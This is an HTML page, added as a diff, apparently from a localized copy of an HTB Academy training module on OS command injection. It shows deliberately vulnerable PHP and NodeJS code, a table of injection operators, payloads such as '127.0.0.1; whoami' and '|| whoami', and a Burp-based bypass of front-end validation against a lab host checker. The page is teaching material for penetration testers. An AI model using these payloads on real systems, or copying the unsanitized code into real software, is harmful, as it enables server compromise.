@@ -1,0 +1,813 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Command Injections · HTB Academy Library</title>
+<meta name="description" content="A Command Injection vulnerability is among the most critical types of vulnerabilities. It allows us to execute system commands directly on the back end hosting server, which could lead to compromising the entire…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Command Injections</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Command Injections</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=penetration-tester">Penetration Tester</a><a class="badge cat-path" href="../../modules/?path=web-penetration-tester">Web Penetration Tester</a><a class="badge cat-path" href="../../modules/?path=crest-cct-app-preparation">CREST CCT APP Preparation</a></div>
+    <h1>Command Injections</h1>
+    <p class="module-summary">A Command Injection vulnerability is among the most critical types of vulnerabilities. It allows us to execute system commands directly on the back end hosting server, which could lead to compromising the entire…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>12 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±36 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>22 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>7.907 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="command-injections" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/command-injections.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Intro to Command Injections<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>A Command Injection vulnerability is among the most critical types of vulnerabilities. It allows us to execute system commands directly on the back-end hosting server, which could lead to compromising the entire network. If a web application uses user-controlled input to execute a system command on the back-end server to retrieve and return specific output, we may be able to inject a malicious payload to subvert the intended command and execute our commands.</p>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">What are Injections</h2>
+<p>Injection vulnerabilities are considered the number 3 risk in <a href="https://owasp.org/www-project-top-ten/" target="_blank" rel="noopener noreferrer">OWASP's Top 10 Web App Risks</a>, given their high impact and how common they are. Injection occurs when user-controlled input is misinterpreted as part of the web query or code being executed, which may lead to subverting the intended outcome of the query to a different outcome that is useful to the attacker.</p>
+<p>There are many types of injections found in web applications, depending on the type of web query being executed. The following are some of the most common types of injections:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>Injection</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>OS Command Injection</td>
+<td>Occurs when user input is directly used as part of an OS command.</td>
+</tr>
+<tr>
+<td>Code Injection</td>
+<td>Occurs when user input is directly within a function that evaluates code.</td>
+</tr>
+<tr>
+<td>SQL Injections</td>
+<td>Occurs when user input is directly used as part of an SQL query.</td>
+</tr>
+<tr>
+<td>Cross-Site Scripting/HTML Injection</td>
+<td>Occurs when exact user input is displayed on a web page.</td>
+</tr>
+</tbody>
+</table></div><p>There are many other types of injections other than the above, like <code>LDAP injection</code>, <code>NoSQL Injection</code>, <code>HTTP Header Injection</code>, <code>XPath Injection</code>, <code>IMAP Injection</code>, <code>ORM Injection</code>, and others. Whenever user input is used within a query without being properly sanitized, it may be possible to escape the boundaries of the user input string to the parent query and manipulate it to change its intended purpose. This is why as more web technologies are introduced to web applications, we will see new types of injections introduced to web applications.</p>
+<hr>
+<h2 id="section-1-h2-2" class="anchored">OS Command Injections</h2>
+<p>When it comes to OS Command Injections, the user input we control must directly or indirectly go into (or somehow affect) a web query that executes system commands. All web programming languages have different functions that enable the developer to execute operating system commands directly on the back-end server whenever they need to. This may be used for various purposes, like installing plugins or executing certain applications.</p>
+<h4>PHP Example</h4>
+<p>For example, a web application written in <code>PHP</code> may use the <code>exec</code>, <code>system</code>, <code>shell_exec</code>, <code>passthru</code>, or <code>popen</code> functions to execute commands directly on the back-end server, each having a slightly different use case. The following code is an example of PHP code that is vulnerable to command injections:</p>
+<div class="code-block"><div class="code-head"><span>PHP</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-PHP"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'filename'</span>])) {
+    <span class="hljs-title function_ invoke__">system</span>(<span class="hljs-string">"touch /tmp/"</span> . <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'filename'</span>] . <span class="hljs-string">".pdf"</span>);
+}
+<span class="hljs-meta">?&gt;</span>
+</code></pre></div><p>Perhaps a particular web application has a functionality that allows users to create a new <code>.pdf</code> document that gets created in the <code>/tmp</code> directory with a file name supplied by the user and may then be used by the web application for document processing purposes. However, as the user input from the <code>filename</code> parameter in the <code>GET</code> request is used directly with the <code>touch</code> command (without being sanitized or escaped first), the web application becomes vulnerable to OS command injection. This flaw can be exploited to execute arbitrary system commands on the back-end server.</p>
+<h4>NodeJS Example</h4>
+<p>This is not unique to <code>PHP</code> only, but can occur in any web development framework or language. For example, if a web application is developed in <code>NodeJS</code>, a developer may use <code>child_process.exec</code> or <code>child_process.spawn</code> for the same purpose. The following example performs a similar functionality to what we discussed above:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">app.<span class="hljs-title function_">get</span>(<span class="hljs-string">"/createfile"</span>, <span class="hljs-keyword">function</span>(<span class="hljs-params">req, res</span>){
+    child_process.<span class="hljs-title function_">exec</span>(<span class="hljs-string">`touch /tmp/<span class="hljs-subst">${req.query.filename}</span>.txt`</span>);
+})
+</code></pre></div><p>The above code is also vulnerable to a command injection vulnerability, as it uses the <code>filename</code> parameter from the <code>GET</code> request as part of the command without sanitizing it first. Both <code>PHP</code> and <code>NodeJS</code> web applications can be exploited using the same command injection methods.</p>
+<p>Likewise, other web development programming languages have similar functions used for the same purposes and, if vulnerable, can be exploited using the same command injection methods. Furthermore, Command Injection vulnerabilities are not unique to web applications but can also affect other binaries and thick clients if they pass unsanitized user input to a function that executes system commands, which can also be exploited with the same command injection methods.</p>
+<p>The following section will discuss different methods of detecting and exploiting command injection vulnerabilities in web applications.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Detection<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>The process of detecting basic OS Command Injection vulnerabilities is the same process for exploiting such vulnerabilities. We attempt to append our command through various injection methods. If the command output changes from the intended usual result, we have successfully exploited the vulnerability. This may not be true for more advanced command injection vulnerabilities because we may utilize various fuzzing methods or code reviews to identify potential command injection vulnerabilities. We may then gradually build our payload until we achieve command injection. This module will focus on basic command injections, where we control user input that is being directly used in a system command execution function without any sanitization.</p>
+<p>To demonstrate this, we will use the exercise found at the end of this section.</p>
+<hr>
+<h2 id="section-2-h2-1" class="anchored">Command Injection Detection</h2>
+<p>When we visit the web application in the below exercise, we see a <code>Host Checker</code> utility that appears to ask us for an IP to check whether it is alive or not:
+<img class="md-image" src="../../assets/media/52/52b696a47fe47408.webp" alt="Image of a Host Checker interface with a text field labeled 'Enter an IP Address' containing '127.0.0.1' and a 'Check' button below." width="1279" height="508" loading="lazy" decoding="async" data-full="../../assets/media/52/52b696a47fe47408.webp" data-caption="Image of a Host Checker interface with a text field labeled 'Enter an IP Address' containing '127.0.0.1' and a 'Check' button below."></p>
+<p>We can try entering the localhost IP <code>127.0.0.1</code> to check the functionality, and as expected, it returns the output of the <code>ping</code> command telling us that the localhost is indeed alive:
+<img class="md-image" src="../../assets/media/ce/cec73caa1a419878.webp" alt="Host Checker interface with a text field for entering an IP address, '127.0.0.1' entered, a 'Check' button, and ping results displayed below." width="1555" height="649" loading="lazy" decoding="async" data-full="../../assets/media/ce/cec73caa1a419878.webp" data-caption="Host Checker interface with a text field for entering an IP address, '127.0.0.1' entered, a 'Check' button, and ping results displayed below."></p>
+<p>Although we do not have access to the source code of the web application, we can confidently guess that the IP we entered is going into a <code>ping</code> command since the output we receive suggests that. As the result shows a single packet transmitted in the ping command, the command used may be as follows:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">ping <span class="hljs-attr">-c</span> 1 OUR_INPUT
+</code></pre></div><p>If our input is not sanitized and escaped before it is used with the <code>ping</code> command, we may be able to inject another arbitrary command. So, let us try to see if the web application is vulnerable to OS command injection.</p>
+<hr>
+<h2 id="section-2-h2-2" class="anchored">Command Injection Methods</h2>
+<p>To inject an additional command to the intended one, we may use any of the following operators:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Injection Operator</strong></th>
+<th><strong>Injection Character</strong></th>
+<th><strong>URL-Encoded Character</strong></th>
+<th><strong>Executed Command</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Semicolon</td>
+<td><code>;</code></td>
+<td><code>%3b</code></td>
+<td>Both</td>
+</tr>
+<tr>
+<td>New Line</td>
+<td><code>\n</code></td>
+<td><code>%0a</code></td>
+<td>Both</td>
+</tr>
+<tr>
+<td>Background</td>
+<td><code>&amp;</code></td>
+<td><code>%26</code></td>
+<td>Both (second output generally shown first)</td>
+</tr>
+<tr>
+<td>Pipe</td>
+<td><code>|</code></td>
+<td><code>%7c</code></td>
+<td>Both (only second output is shown)</td>
+</tr>
+<tr>
+<td>AND</td>
+<td><code>&amp;&amp;</code></td>
+<td><code>%26%26</code></td>
+<td>Both (only if first succeeds)</td>
+</tr>
+<tr>
+<td>OR</td>
+<td><code>||</code></td>
+<td><code>%7c%7c</code></td>
+<td>Second (only if first fails)</td>
+</tr>
+<tr>
+<td>Sub-Shell</td>
+<td><code>``</code></td>
+<td><code>%60%60</code></td>
+<td>Both <strong>(Linux-only)</strong></td>
+</tr>
+<tr>
+<td>Sub-Shell</td>
+<td><code>$()</code></td>
+<td><code>%24%28%29</code></td>
+<td>Both <strong>(Linux-only)</strong></td>
+</tr>
+</tbody>
+</table></div><p>We can use any of these operators to inject another command so <code>both</code> or <code>either</code> of the commands get executed. <code>We would write our expected input (e.g., an IP), then use any of the above operators, and then write our new command.</code></p>
+<p>In general, for basic command injection, all of these operators can be used for command injections <code>regardless of the web application language, framework, or back-end server</code>. So, if we are injecting in a <code>PHP</code> web application running on a <code>Linux</code> server, or a <code>.Net</code> web application running on a <code>Windows</code> back-end server, or a <code>NodeJS</code> web application running on a <code>macOS</code> back-end server, our injections should work regardless.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: The only exception may be the semi-colon <code>;</code>, which will not work if the command was being executed with <code>Windows Command Line (CMD)</code>, but would still work if it was being executed with <code>Windows PowerShell</code>.</p>
+    </div>
+</div>
+<p>In the next section, we will attempt to use one of the above injection operators to exploit the <code>Host Checker</code> exercise.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Injecting Commands<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>So far, we have found the <code>Host Checker</code> web application to be potentially vulnerable to command injections and discussed various injection methods we may utilize to exploit the web application. So, let's start our command injection attempts with the semi-colon operator (<code>;</code>).</p>
+<hr>
+<h2 id="section-3-h2-1" class="anchored">Injecting Our Command</h2>
+<p>We can add a semi-colon after our input IP <code>127.0.0.1</code>, and then append our command (e.g. <code>whoami</code>), such that the final payload we will use is (<code>127.0.0.1; whoami</code>), and the final command to be executed would be:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">ping <span class="hljs-attr">-c</span> 1 127.0.0.1; <span class="hljs-built_in">whoami</span>
+</code></pre></div><p>First, let's try running the above command on our Linux VM to ensure it does run:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_">21y4d@htb[/htb]$ </span><span class="language-bash">ping <span class="hljs-attr">-c</span> 1 127.0.0.1; <span class="hljs-built_in">whoami</span></span>
+
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=1.03 ms
+
+--- 127.0.0.1 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 1.034/1.034/1.034/0.000 ms
+21y4d
+</code></pre></div><p>As we can see, the final command successfully runs, and we get the output of both commands (as mentioned in the previous table for <code>;</code>). Now, we can try using our previous payload in the <code>Host Checker</code> web application:
+<img class="md-image" src="../../assets/media/da/da6d76a4d32fa1cb.webp" alt="Host Checker interface with a text field for entering an IP address, showing '127.0.0.1; whoami' entered, a 'Check' button, and a tooltip saying 'Match the requested format'." width="1284" height="520" loading="lazy" decoding="async" data-full="../../assets/media/da/da6d76a4d32fa1cb.webp" data-caption="Host Checker interface with a text field for entering an IP address, showing '127.0.0.1; whoami' entered, a 'Check' button, and a tooltip saying 'Match the requested format'."></p>
+<p>As we can see, the web application refused our input, as it seems only to accept input in an IP format. However, from the look of the error message, it appears to be originating from the front-end rather than the back-end. We can double-check this with the <code>Firefox Developer Tools</code> by clicking <code>[CTRL + SHIFT + E]</code> to show the Network tab and then clicking on the <code>Check</code> button again:</p>
+<p><img class="md-image" src="../../assets/media/65/658e8bd5e83b19aa.webp" alt="Developer tools interface showing Network tab. Instructions: Perform a request or click 'Reload' for network activity details. Click stopwatch icon for performance analysis. No requests displayed." width="1026" height="331" loading="lazy" decoding="async" data-full="../../assets/media/65/658e8bd5e83b19aa.webp" data-caption="Developer tools interface showing Network tab. Instructions: Perform a request or click 'Reload' for network activity details. Click stopwatch icon for performance analysis. No requests displayed."></p>
+<p>As we can see, no new network requests were made when we clicked on the <code>Check</code> button, yet we got an error message. This indicates that the <code>user input validation is happening on the front-end</code>.</p>
+<p>This appears to be an attempt at preventing us from sending malicious payloads by only allowing user input in an IP format. <code>However, it is very common for developers only to perform input validation on the front-end while not validating or sanitizing the input on the back-end.</code> This occurs for various reasons, like having two different teams working on the front-end/back-end or trusting front-end validation to prevent malicious payloads.</p>
+<p>However, as we will see, front-end validations are usually not enough to prevent injections, as they can be very easily bypassed by sending custom HTTP requests directly to the back-end.</p>
+<hr>
+<h2 id="section-3-h2-2" class="anchored">Bypassing Front-End Validation</h2>
+<p>The easiest method to customize the HTTP requests being sent to the back-end server is to use a web proxy that can intercept the HTTP requests being sent by the application. To do so, we can start <code>Burp Suite</code> or <code>ZAP</code> and configure Firefox to proxy the traffic through them. Then, we can enable the proxy intercept feature, send a standard request from the web application with any IP (e.g. <code>127.0.0.1</code>), and send the intercepted HTTP request to <code>repeater</code> by clicking  <code>[CTRL + R]</code>, and we should have the HTTP request for customization:</p>
+<h4>Burp POST Request</h4>
+<p><img class="md-image" src="../../assets/media/0f/0f8397bc905681e0.webp" alt="HTTP request details in raw format, showing headers like Host, User-Agent, and Content-Type, with IP set to 127.0.0.1." width="1193" height="434" loading="lazy" decoding="async" data-full="../../assets/media/0f/0f8397bc905681e0.webp" data-caption="HTTP request details in raw format, showing headers like Host, User-Agent, and Content-Type, with IP set to 127.0.0.1."></p>
+<p>We can now customize our HTTP request and send it to see how the web application handles it. We will start by using the same previous payload (<code>127.0.0.1; whoami</code>). We should also URL-encode our payload to ensure it gets sent as we intend. We can do so by selecting the payload and then clicking <code>[CTRL + U]</code>. Finally, we can click <code>Send</code> to send our HTTP request:</p>
+<h4>Burp POST Request</h4>
+<p><img class="md-image" src="../../assets/media/d9/d9eb79d768c2e1cc.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP '127.0.0.1; whoami'. The response displays HTML with a ping result for 127.0.0.1." width="1448" height="488" loading="lazy" decoding="async" data-full="../../assets/media/d9/d9eb79d768c2e1cc.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP '127.0.0.1; whoami'. The response displays HTML with a ping result for 127.0.0.1."></p>
+<p>As we can see, the response we got this time contains the output of the <code>ping</code> command and the result of the <code>whoami</code> command, <code>meaning that we successfully injected our new command</code>.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Other Injection Operators<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Before we move on, let us try a few other injection operators and see how differently the web application would handle them.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">AND Operator</h2>
+<p>We can start with the <code>AND</code> (<code>&amp;&amp;</code>) operator, such that our final payload would be (<code>127.0.0.1 &amp;&amp; whoami</code>), and the final executed command would be the following:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">ping <span class="hljs-attr">-c</span> 1 127.0.0.1 &amp;&amp; <span class="hljs-built_in">whoami</span>
+</code></pre></div><p>As we always should, let's try to run the command on our Linux VM first to ensure that it is a working command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_">21y4d@htb[/htb]$ </span><span class="language-bash">ping <span class="hljs-attr">-c</span> 1 127.0.0.1 &amp;&amp; <span class="hljs-built_in">whoami</span></span>
+
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=1.03 ms
+
+--- 127.0.0.1 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 1.034/1.034/1.034/0.000 ms
+21y4d
+</code></pre></div><p>As we can see, the command does run, and we get the same output we got previously. Try to refer to the injection operators table from the previous section and see how the <code>&amp;&amp;</code> operator is different (if we do not write an IP and start directly with <code>&amp;&amp;</code>, would the command still work?).</p>
+<p>Now, we can do the same thing we did before by copying our payload, pasting it in our HTTP request in <code>Burp Suite</code>, URL-encoding it, and then finally sending it:
+<img class="md-image" src="../../assets/media/10/1054b7d32fe83c9c.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP '127.0.0.1+%26%26+whoami'. The response displays HTML with a ping result for 127.0.0.1." width="1444" height="487" loading="lazy" decoding="async" data-full="../../assets/media/10/1054b7d32fe83c9c.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP '127.0.0.1+%26%26+whoami'. The response displays HTML with a ping result for 127.0.0.1."></p>
+<p>As we can see, we successfully injected our command and received the expected output of both commands.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">OR Operator</h2>
+<p>Finally, let us try the <code>OR</code> (<code>||</code>) injection operator. The <code>OR</code> operator only executes the second command if the first command fails to execute. This may be useful for us in cases where our injection would break the original command without having a solid way of having both commands work. So, using the <code>OR</code> operator would make our new command execute if the first one fails.</p>
+<p>If we try to use our usual payload with the <code>||</code> operator (<code>127.0.0.1 || whoami</code>), we will see that only the first command would execute:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_">21y4d@htb[/htb]$ </span><span class="language-bash">ping <span class="hljs-attr">-c</span> 1 127.0.0.1 || <span class="hljs-built_in">whoami</span></span>
+
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.635 ms
+
+--- 127.0.0.1 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.635/0.635/0.635/0.000 ms
+</code></pre></div><p>This is because of how <code>bash</code> commands work. As the first command returns exit code <code>0</code> indicating successful execution, the <code>bash</code> command stops and does not try the other command. It would only attempt to execute the other command if the first command failed and returned an exit code <code>1</code>.</p>
+<p><code>Try using the above payload in the HTTP request, and see how the web application handles it.</code></p>
+<p>Let us try to intentionally break the first command by not supplying an IP and directly using the <code>||</code> operator (<code>|| whoami</code>), such that the <code>ping</code> command would fail and our injected command gets executed:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_">21y4d@htb[/htb]$ </span><span class="language-bash">ping <span class="hljs-attr">-c</span> 1 || <span class="hljs-built_in">whoami</span></span>
+
+ping: usage error: Destination address required
+21y4d
+</code></pre></div><p>As we can see, this time, the <code>whoami</code> command did execute after the <code>ping</code> command failed and gave us an error message. So, let us now try the (<code>|| whoami</code>) payload in our HTTP request:
+<img class="md-image" src="../../assets/media/57/5724d73253da03b0.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '|+whoami'. The response displays HTML with a form for entering an IP address and a 'Check' button." width="1445" height="484" loading="lazy" decoding="async" data-full="../../assets/media/57/5724d73253da03b0.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '|+whoami'. The response displays HTML with a form for entering an IP address and a 'Check' button."></p>
+<p>We see that this time we only got the output of the second command as expected. With this, we are using a much simpler payload and getting a much cleaner result.</p>
+<p>Such operators can be used for various injection types, like SQL injections, LDAP injections, XSS, SSRF, XXE, etc. We have created a list of the most common operators that can be used for injections:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Injection Type</strong></th>
+<th><strong>Operators</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>SQL Injection</td>
+<td><code>'</code> <code>,</code> <code>;</code> <code>--</code> <code>/* */</code></td>
+</tr>
+<tr>
+<td>Command Injection</td>
+<td><code>;</code> <code>&amp;&amp;</code></td>
+</tr>
+<tr>
+<td>LDAP Injection</td>
+<td><code>*</code> <code>(</code> <code>)</code> <code>&amp;</code> <code>|</code></td>
+</tr>
+<tr>
+<td>XPath Injection</td>
+<td><code>'</code> <code>or</code> <code>and</code> <code>not</code> <code>substring</code> <code>concat</code> <code>count</code></td>
+</tr>
+<tr>
+<td>OS Command Injection</td>
+<td><code>;</code> <code>&amp;</code> <code>|</code></td>
+</tr>
+<tr>
+<td>Code Injection</td>
+<td><code>'</code> <code>;</code> <code>--</code> <code>/* */</code> <code>$()</code> <code>${}</code> <code>#{}</code> <code>%{}</code> <code>^</code></td>
+</tr>
+<tr>
+<td>Directory Traversal/File Path Traversal</td>
